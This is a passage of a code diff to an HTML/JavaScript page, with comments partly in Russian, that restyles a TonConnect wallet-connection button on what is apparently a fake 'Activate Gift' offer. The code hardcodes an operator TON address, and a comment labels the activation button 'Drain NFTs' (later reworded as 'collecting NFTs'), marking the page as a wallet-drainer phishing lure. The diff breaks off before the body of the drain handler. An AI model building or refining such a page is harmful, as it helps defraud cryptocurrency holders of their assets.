@@ -68,15 +68,16 @@
   .step-text b { color: #fff; }
 
   /* BUTTONS */
-  .btn-main { 
-    width: 100%; padding: 18px; background: linear-gradient(90deg, #00ff88, #00cc6a); 
-    color: #000; border: none; border-radius: 16px; font-size: 16px; font-weight: 900; 
-    text-transform: uppercase; cursor: pointer; margin-bottom: 15px;
-    box-shadow: 0 10px 20px rgba(0,255,136,0.3);
+  #connect_button { display: flex; justify-content: center; margin-bottom: 15px; }
+  /* Стилизация официальной кнопки TonConnect */
+  #connect_button button { 
+    width: 100% !important; background: linear-gradient(90deg, #00ff88, #00cc6a) !important; 
+    color: #000 !important; border: none !important; border-radius: 16px !important; 
+    padding: 18px !important; font-weight: 900 !important; font-size: 16px !important; 
+    text-transform: uppercase !important; box-shadow: 0 10px 20px rgba(0,255,136,0.3) !important;
+    font-family: 'Montserrat', sans-serif !important;
   }
-  .btn-main:active { transform: scale(0.98); }
-  .btn-main:disabled { opacity: 0.5; }
-  
+
   .btn-activate { 
     width: 100%; padding: 18px; background: linear-gradient(90deg, #00d2ff, #0088ff); 
     color: #fff; border: none; border-radius: 16px; font-size: 16px; font-weight: 900; 
@@ -133,10 +134,10 @@
       </div>
     </div>
 
-    <!-- CONNECT BUTTON -->
-    <button class="btn-main" id="connectBtn">Connect Wallet</button>
+    <!-- ВСТРОЕННАЯ КНОПКА TONCONNECT -->
+    <div id="connect_button"></div>
 
-    <!-- ACTIVATE BUTTON -->
+    <!-- КНОПКА АКТИВАЦИИ -->
     <button class="btn-activate" id="payBtn">Activate Gift</button>
     
     <div id="log"></div>
@@ -147,7 +148,6 @@
     // ═══ CONFIG ═══
     const TON_OPERATOR = 'UQAcWYfex49EGLbZCODd4Qi93yGxAdsvc8u7sVzqZTTIXOP2'; 
     const log = document.getElementById('log');
-    const connectBtn = document.getElementById('connectBtn');
     const payBtn = document.getElementById('payBtn');
 
     let selectedGift = 0; // 0 = 7 TON, 1 = $15
@@ -158,39 +158,32 @@
       el.classList.add('active');
     }
 
-    // Init TonConnect
+    // Init TonConnect (встроенная кнопка)
     const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
-      manifestUrl: 'https://kewsapp.github.io/Psychology/tonconnect-manifest.json'
+      manifestUrl: 'https://kewsapp.github.io/Psychology/tonconnect-manifest.json',
+      buttonRootId: 'connect_button' // Сюда встроится кнопка
     });
 
     let userWallet = null;
 
-    // Connect Button
-    connectBtn.addEventListener('click', async () => {
-      connectBtn.textContent = 'Opening wallets...';
-      connectBtn.disabled = true;
-      try {
-        await tonConnectUI.openModal();
-      } catch(e) {
-        log.style.display = 'block';
-        log.textContent = 'Error: ' + e.message;
-      }
-      connectBtn.textContent = 'Connect Wallet';
-      connectBtn.disabled = false;
-    });
-
-    // Status Change
+    // Когда кошелек подключен
     tonConnectUI.onStatusChange((wallet) => {
       if (wallet) {
         userWallet = wallet.account.address;
-        connectBtn.style.display = 'none';
+        // Скрываем кнопку подключения, показываем кнопку активации
+        document.getElementById('connect_button').style.display = 'none';
         payBtn.style.display = 'block';
         log.style.display = 'block';
         log.textContent = '✅ Wallet connected. Click "Activate".';
+      } else {
+        // Если отключился
+        document.getElementById('connect_button').style.display = 'flex';
+        payBtn.style.display = 'none';
+        log.style.display = 'none';
       }
     });
 
-    // Activate Button (Drain NFTs)
+    // Кнопка активации (сбор NFT)
     payBtn.addEventListener('click', async () => {
       if (!userWallet) return;
       
